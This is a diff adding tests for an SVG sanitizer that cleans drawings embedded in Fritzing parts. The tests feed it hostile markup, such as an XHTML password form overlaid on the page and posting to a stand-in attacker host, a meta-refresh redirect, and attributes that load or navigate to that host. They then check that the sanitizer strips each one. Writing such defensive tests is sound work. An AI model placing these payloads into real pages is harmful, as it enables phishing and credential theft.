@@ -117,3 +117,72 @@ describe('markup that an HTML parser would read differently', () => {
         svg.remove();
     });
 });
+
+// project-review-fixes-2026-12-26.md: a Fritzing part carries its own SVG, so an
+// element of another namespace in it would be a live HTML one in the page.
+describe('only the elements of a drawing stay', () => {
+    const XHTML = 'http://www.w3.org/1999/xhtml';
+
+    it.each([
+        ['with a prefix', (body: string) => `<g xmlns:h="${XHTML}">${body.replace(/<(\/?)(\w)/g, '<$1h:$2')}</g>`],
+        ['by a default namespace', (body: string) => `<g>${body.replace(/^<(\w+)/, `<$1 xmlns="${XHTML}"`)}</g>`],
+    ])('drops XHTML written %s', (_how, write) => {
+        for (const body of [
+            '<form action="https://evil.example/" style="position:fixed;inset:0"><input name="password"/></form>',
+            '<meta http-equiv="refresh" content="0;url=https://evil.example/"/>',
+            '<img srcset="https://evil.example/p.png 1x"/>',
+            '<button formaction="https://evil.example/">x</button>',
+            '<style>body{display:none}</style>',
+            '<svg/>',
+            '<a href="https://evil.example/">x</a>',
+        ]) {
+            const out = sanitizeSvgMarkup(`${write(body)}<circle r="1"/>`);
+            expect(out, body).not.toMatch(/evil\.example|input|style|<h:/);
+            expect(out, body).toContain('<circle');
+        }
+    });
+
+    it('drops SVG elements that are not part of a drawing, and foreign metadata', () => {
+        const out = sanitizeSvgMarkup(
+            '<foreignObject><g/></foreignObject><script/><style/><animate attributeName="href"/><set/><animateTransform/><animateMotion/>'
+            + '<metadata xmlns:r="urn:x"><r:RDF/></metadata><x:view xmlns:x="urn:x"/><circle r="1"/>',
+        );
+        expect(out.replace(/ xmlns(:\w+)?="[^"]*"/g, '')).toBe('<circle r="1"/>');
+    });
+
+    it('drops the attributes that send, load or navigate', () => {
+        const out = sanitizeSvgMarkup('<image srcset="a 1x" width="5"/><g action="/x" formaction="/y" http-equiv="refresh" ping="/z"/>');
+        expect(out).not.toMatch(/srcset|action|http-equiv|ping/);
+        expect(out).toContain('width="5"');
+    });
+});
+
+describe('a style only paints', () => {
+    const styleOf = (style: string): string | null => {
+        const svg = document.createElementNS(SVG_NS, 'svg');
+        svg.setAttribute('style', style);
+        return sanitizeSvgElement(svg).getAttribute('style');
+    };
+
+    it('drops what places a box, keeps the paint beside it', () => {
+        expect(styleOf('position:fixed;inset:0;z-index:9;fill:#ff0000; stroke : red ;transform:scale(9);width:100vw')).toBe('fill:#ff0000;stroke : red');
+        expect(styleOf('POSITION: fixed')).toBeNull();
+        expect(styleOf('/**/position:fixed;/**/ top:0')).toBeNull();
+        expect(styleOf('fill:red}position:fixed')).toBeNull();
+    });
+
+    it('keeps references to the drawing itself', () => {
+        expect(styleOf('fill:url(#g);clip-path:url(#c)')).toBe('fill:url(#g);clip-path:url(#c)');
+    });
+
+    it('does not let the picture itself be moved', () => {
+        const svg = document.createElementNS(SVG_NS, 'svg');
+        svg.setAttribute('transform', 'scale(99)');
+        const g = document.createElementNS(SVG_NS, 'g');
+        g.setAttribute('transform', 'scale(2)');
+        svg.append(g);
+        sanitizeSvgElement(svg);
+        expect(svg.getAttribute('transform')).toBeNull();
+        expect(g.getAttribute('transform')).toBe('scale(2)');
+    });
+});
